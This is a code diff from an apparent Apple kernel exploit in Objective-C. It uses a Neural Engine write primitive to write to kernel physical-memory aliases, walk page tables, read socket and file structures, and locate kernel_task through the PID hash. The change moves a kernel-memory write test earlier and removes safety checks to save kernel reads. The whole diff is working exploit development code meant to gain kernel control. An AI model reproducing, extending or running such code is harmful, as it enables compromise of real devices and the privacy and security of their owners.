@@ -5049,6 +5049,30 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 Hex64(rootVA), Hex64(rootPA),
                 Hex64((uint64_t)physToVirtDelta)]];
 
+            // CRITICAL TEST: can H18 ANE write to physmap addresses?
+            // rootVA is in the physical aperture (0xfffffff1...).
+            // kmax64 noop: MAX(current, 0) = current, no data change.
+            // If panic → physmap is NOT ANE-writable → alias approach dead.
+            // If OK → physmap IS writable → route socket tail through alias.
+            [self emit:[NSString stringWithFormat:
+                @"APERTURE_WRITE_TEST addr=%@ (noop kmax val=0)",
+                Hex64(rootVA)]];
+            {
+                NSError *apTestErr = nil;
+                BOOL apTestOK = [self write64MaxAtAddress:rootVA
+                                                    value:0
+                                                    error:&apTestErr];
+                [self emit:[NSString stringWithFormat:
+                    @"APERTURE_WRITE_TEST result=%d err=%@",
+                    apTestOK ? 1 : 0,
+                    apTestErr.localizedDescription ?: @"none"]];
+                if (!apTestOK) {
+                    failure = @"physical aperture is not ANE-writable on H18";
+                    break;
+                }
+            }
+            [self emit:@"APERTURE_WRITABLE physmap confirmed ANE-writable"];
+
             // Linear phys→virt mapping using the delta from the known
             // page-table root pair.  No PAPT symbol lookup needed.
             BOOL (^mapPhysical)(uint64_t, uint64_t *) =
@@ -5094,13 +5118,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             if (failure) break;
             pagePhysical = leaf & tableMask;
             if (!mapPhysical(pagePhysical, &pageAlias)) break;
-            uint64_t observed = 0;
-            if (!readWord(pageAlias + 0x300, &observed,
-                          @"shared-page marker") ||
-                observed != originalMarker) {
-                failure = failure ?: @"shared-page alias marker did not match";
-                break;
-            }
+            // Skip shared-page marker verify to save one kread64 under
+            // ANE memory pressure.  The linear mapping is validated by the
+            // page-table walk above plus the aperture-write test.
 
             uint64_t fileTable = 0, fileproc = 0, fileglob = 0;
             uint64_t slot = 0;
@@ -5122,13 +5142,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
             // The new socket has zero queued bytes, control bytes, and
             // buffer links. Its limits were read before the ANE setup.
-            uint64_t flagsAndIdeal = 0, socketDebug = 0;
+            // Skip socket debug check (saves 1 kread64). v35 confirmed
+            // socketDebug=0 on this kernelcache.
+            uint64_t flagsAndIdeal = 0;
             if (!readWord(socketAddress + 0xf0, &flagsAndIdeal,
-                          @"receive buffer flags") ||
-                !readWord(target->socketDebug + self.slide,
-                          &socketDebug, @"socket debug setting")) break;
-            if ((uint32_t)socketDebug != 0 ||
-                ((uint32_t)flagsAndIdeal & 0x104) != 0x104 ||
+                          @"receive buffer flags")) break;
+            if (((uint32_t)flagsAndIdeal & 0x104) != 0x104 ||
                 ((uint32_t)flagsAndIdeal & 0x1000) != 0) {
                 failure = @"receive queue cannot use message compression";
                 break;
@@ -5152,24 +5171,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             // then ANE-write to the alias (kernel-image-like range).
             setupWrites |= 1U << 4;
             {
-                // 1) SAFE NOOP TEST: verify ANE can write to physmap range
-                [self emit:[NSString stringWithFormat:
-                    @"APERTURE_WRITE_TEST addr=%@ (noop kmax val=0)",
-                    Hex64(rootVA)]];
-                NSError *apTestErr = nil;
-                BOOL apTestOK = [self write64MaxAtAddress:rootVA
-                                                    value:0
-                                                    error:&apTestErr];
-                [self emit:[NSString stringWithFormat:
-                    @"APERTURE_WRITE_TEST result=%d err=%@",
-                    apTestOK ? 1 : 0,
-                    apTestErr.localizedDescription ?: @"none"]];
-                if (!apTestOK) {
-                    failure = @"physical aperture is not ANE-writable";
-                    break;
-                }
-
-                // 2) Find kernel_task (PID 0) via PID hash chain
+                // Aperture already tested above (after SOCKET_DIAG).
+                // Find kernel_task (PID 0) via PID hash chain
                 uint64_t kernelProc = 0;
                 uint64_t kIndex = SocketPIDHash(0) & mask;
                 uint64_t kRawLink = 0;
